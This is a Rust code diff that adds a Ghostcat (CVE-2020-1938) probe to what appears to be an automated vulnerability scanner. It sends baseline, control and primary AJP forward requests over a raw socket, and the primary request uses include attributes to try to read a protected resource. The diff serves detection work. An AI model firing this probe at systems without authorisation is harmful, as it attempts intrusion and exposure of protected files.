@@ -5,6 +5,7 @@ use super::builder::{RequestSpec, build_request};
 use super::clients::{Clients, Followed, MAX_REDIRECTS, Seen};
 use super::delete::{note_creation, out_req};
 use crate::agent::budget::RunBudget;
+use crate::agent::exec::ajp;
 use crate::agent::oracle;
 use crate::agent::types::{PlannedCase, ProbeOracle, RedirectHop};
 
@@ -236,6 +237,61 @@ pub fn send_with_probe_oracle(
                 evidence.oast_unavailable = true;
             }
         }
+        // Ghostcat (CVE-2020-1938): AJP is a raw side channel on a different port than the HTTP
+        // target, so the three legs go over a bare TCP socket, not this function's HTTP clients.
+        // The case still names the HTTP URL (budgeting, logging, and the transport's own primary
+        // request), but the differential itself is three AJP forward requests to
+        // `<target's host>:port`. Each leg is exactly one request, charged like
+        // `send_companion`, and is never re-sent. The forward request's `uri`/`query` are the
+        // case's serve path for every leg, so the include attribute is the only variable:
+        // baseline carries none, the control carries the serve path itself (it must NOT leak —
+        // it pins that the probe shape, not the endpoint, is what differs), and the primary
+        // carries `probe_path`, the protected resource. Budget-exhausted legs are recorded as
+        // such (transport note) rather than left `None`: the judge refuses to attribute a
+        // differential it only half-measured.
+        Some(ProbeOracle::GhostcatDifferential { probe_path, port }) => {
+            let Ok(url) = reqwest::Url::parse(target) else {
+                return Err(
+                    "ghostcat probe: the target is not an http(s) URL; no host to connect to"
+                        .into(),
+                );
+            };
+            let host = url.host_str().unwrap_or("").to_string();
+            // Serve path: the primary URL's path (query stripped) — the forward's `uri`.
+            let serve = reqwest::Url::parse(&spec.url)
+                .map(|u| u.path().to_string())
+                .ok()
+                .filter(|p| !p.is_empty())
+                .unwrap_or_else(|| {
+                    spec.path
+                        .split('?')
+                        .next()
+                        .filter(|p| !p.is_empty())
+                        .map(std::string::ToString::to_string)
+                        .unwrap_or_else(|| "/".to_string())
+                });
+            let mut ev = ajp::AjpEvidence::default();
+            let mut legs = |attributes: Vec<(String, String)>| {
+                send_ghostcat_leg(budget, host.clone(), *port, &serve, attributes)
+            };
+            ev.baseline = Some(legs(vec![]).unwrap_or(ajp::AjpLeg {
+                transport: Some("baseline leg not recorded".into()),
+                ..Default::default()
+            }));
+            ev.control = Some(
+                legs(ajp::include_attrs(&serve, &serve)).unwrap_or(ajp::AjpLeg {
+                    transport: Some("control leg not recorded".into()),
+                    ..Default::default()
+                }),
+            );
+            ev.primary = Some(legs(ajp::include_attrs(&serve, probe_path)).unwrap_or(
+                ajp::AjpLeg {
+                    transport: Some("primary leg not recorded".into()),
+                    ..Default::default()
+                },
+            ));
+            evidence.ghostcat = Some(ev);
+        }
         _ => {}
     }
 
@@ -297,4 +353,32 @@ pub fn send_with_probe_oracle(
         final_url,
         evidence,
     })
+}
+
+/// One leg of the Ghostcat differential, sent over a raw TCP socket and recorded.
+/// A leg the budget refused is still recorded, with its own note: the judge must be able
+/// to tell "the budget refused this leg" from "the target refused the request" — conflating
+/// the two turns a budget refusal into a false "patched default" reading.
+fn send_ghostcat_leg(
+    budget: &mut RunBudget,
+    host: String,
+    port: u16,
+    serve: &str,
+    attributes: Vec<(String, String)>,
+) -> Option<ajp::AjpLeg> {
+    if let Err(m) = budget.take_request(&host) {
+        return Some(ajp::AjpLeg {
+            transport: Some(format!("budget refused: {m} (this leg was not sent)")),
+            ..Default::default()
+        });
+    }
+    let req = ajp::ForwardRequest {
+        method: 0x02, // GET
+        uri: serve.to_string(),
+        query_string: serve.to_string(),
+        port,
+        attributes,
+        secret: None,
+    };
+    Some(ajp::leg_from_io(&ajp::send_forward(&host, port, &req)))
 }
